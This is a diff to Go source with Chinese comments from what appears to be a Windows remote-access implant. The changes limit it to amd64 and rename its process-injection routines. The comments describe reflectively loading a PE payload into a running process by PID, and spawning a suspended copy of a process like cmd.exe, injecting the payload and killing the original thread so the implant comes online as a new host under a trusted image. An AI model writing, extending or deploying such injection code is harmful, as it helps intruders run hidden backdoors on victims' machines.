@@ -1,4 +1,4 @@
-//go:build windows
+//go:build windows && amd64
 
 package main
 
@@ -576,21 +576,14 @@ func createSuspendedProcess(imagePath string) (procHandle uintptr, threadHandle 
 // currentProcessID 返回当前进程 PID。
 func currentProcessID() uint32 { return uint32(syscall.Getpid()) }
 
-// isPEPayload 判断载荷是否为 PE 映像（反射加载格式）：注入链路的产物是
-// windows/amd64 可执行文件的 hex 文本，解码后以 "MZ" 开头；旧版监听器生成的
-// donut shellcode 不是 PE，走兼容路径。
-func isPEPayload(data []byte) bool {
-	return len(data) >= 2 && data[0] == 'M' && data[1] == 'Z'
-}
-
 // getProcessID 返回进程句柄对应的 PID。
 func getProcessID(proc uintptr) uint32 {
 	id, _, _ := reflKernel32.NewProc("GetProcessId").Call(proc)
 	return uint32(id)
 }
 
-// injectPEPayload 把 PE 载荷反射加载进已有 PID 的进程（0xB4）。
-func injectPEPayload(pid int, peData []byte) error {
+// injectPEPayload64 把 PE32+ 载荷反射加载进已有 PID 的 64 位进程（0xB4）。
+func injectPEPayload64(pid int, peData []byte) error {
 	alive, err := injectPE(uint32(pid), peData, false)
 	if err != nil {
 		return err
@@ -601,12 +594,12 @@ func injectPEPayload(pid int, peData []byte) error {
 	return nil
 }
 
-// cloneAndInjectPE 以模板进程映像创建新进程，把 PE 载荷反射加载进去（0xA3）。
+// cloneAndInjectPE64 以 64 位模板进程映像创建新进程，把 PE32+ 载荷反射加载进去（0xA3）。
 //
 // 新进程以**挂起**方式创建（CREATE_SUSPENDED）：这样模板进程的主线程在注入完成
 // 前不会执行（cmd.exe / ping.exe 这类无参启动会立刻退出），注入成功后终止该
 // 挂起的主线程——载荷线程接管进程，进程存活并作为独立主机上线。
-func cloneAndInjectPE(templatePID int, peData []byte) error {
+func cloneAndInjectPE64(templatePID int, peData []byte) error {
 	imagePath, err := templateImagePath(templatePID)
 	if err != nil {
 		// 取不到完整路径时回落到 Toolhelp 快照里的映像基名（与平台内置后门取舍一致）。
